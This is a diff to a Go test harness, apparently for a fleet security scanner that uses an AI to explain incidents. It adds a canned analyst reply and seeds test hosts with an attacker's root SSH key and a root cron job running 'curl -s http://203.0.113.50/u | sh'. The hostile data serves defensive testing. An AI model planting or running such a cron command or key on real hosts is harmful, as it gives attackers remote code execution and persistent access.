@@ -6,6 +6,7 @@ import (
 	"net/http"
 	"os"
 	"strconv"
+	"strings"
 	"testing"
 	"time"
 
@@ -18,8 +19,15 @@ import (
 
 type harnessAI struct{}
 
-func (harnessAI) Complete(context.Context, ai.Request) (string, error) {
+func (harnessAI) Complete(_ context.Context, r ai.Request) (string, error) {
 	time.Sleep(500 * time.Millisecond)
+	if strings.Contains(r.System, "incident analyst") {
+		return `{"summary":"A program planted in /tmp runs on many hosts, and the same unknown SSH key was added to several of them shortly after. This looks like one attacker moving across the fleet with a stolen key. Treat the involved hosts as compromised until checked.",
+"steps":[{"event":"E1","meaning":"The first sign: a hidden program in /tmp started listening for connections."},{"event":"E2","meaning":"The same program appeared on another host, so it spread."}],
+"entry_point":"The data does not show how the attacker first got in.",
+"spread":"Most likely with the SSH key that was added to several hosts.",
+"unrelated":[],"next_steps":["On each host, run ls -la /tmp/.x and ps -ef | grep /tmp/.x to confirm the program.","Remove the unknown SSH key once you have confirmed nobody on the team owns it (needs a human decision)."],"confidence":"medium"}`, nil
+	}
 	return `{"summary":"A program is running from /tmp and listening on port 4444. Treat this host as possibly compromised and investigate the process first.",
 "findings":[{"id":"F1","name":"P2 Process is running from an unusual location: /tmp/.x","verdict":"likely_malicious","explanation":"A shell connected to a network socket is a classic reverse shell.","next_steps":["Run ps -fp 9 to see who started it","Check ss -tnp for the remote address"]},{"id":"F2","name":"nope","verdict":"suspicious","explanation":"x"}],
 "review":[{"id":"R4","name":"account deploy","recommendation":"unsure","reason":"Confirm you created the deploy account."},{"id":"R2","name":"tcp 0.0.0.0:4444","recommendation":"suspicious","reason":"Port 4444 is commonly used by attack tools."}]}`, nil
@@ -97,7 +105,23 @@ func seedFleet(t *testing.T, st *store.Store, bad collect.Facts, n int) {
 			f = bad
 		}
 		f.Host.Hostname = h.Name
-		if _, err := scan.Process(ctx, st, scan.Meta{Target: h.Name, StartedAt: time.Now()}, f, nil); err != nil {
+		if _, err := scan.Process(ctx, st, scan.Meta{Target: h.Name, StartedAt: time.Now().Add(-48 * time.Hour)}, f, nil); err != nil {
+			t.Fatal(err)
+		}
+	}
+	// Later, an attacker's key and a download job show up on a few hosts.
+	for _, i := range []int{0, 3, 7} {
+		if i >= n {
+			continue
+		}
+		f := clean
+		if i%10 == 0 {
+			f = bad
+		}
+		f.Host.Hostname = hosts[i].Name
+		f.Keys = append(append([]collect.AuthKey(nil), f.Keys...), collect.AuthKey{User: "root", File: "/root/.ssh/authorized_keys", Type: "ssh-ed25519", Fingerprint: "SHA256:Zm9yZWlnbmtleQ", Comment: "x@kali"})
+		f.Cron = append(append([]collect.CronEntry(nil), f.Cron...), collect.CronEntry{Source: "/var/spool/cron/crontabs/root", User: "root", Schedule: "*/5 * * * *", Command: "curl -s http://203.0.113.50/u | sh"})
+		if _, err := scan.Process(ctx, st, scan.Meta{Target: hosts[i].Name, StartedAt: time.Now().Add(-time.Duration(10-i) * time.Hour)}, f, nil); err != nil {
 			t.Fatal(err)
 		}
 	}
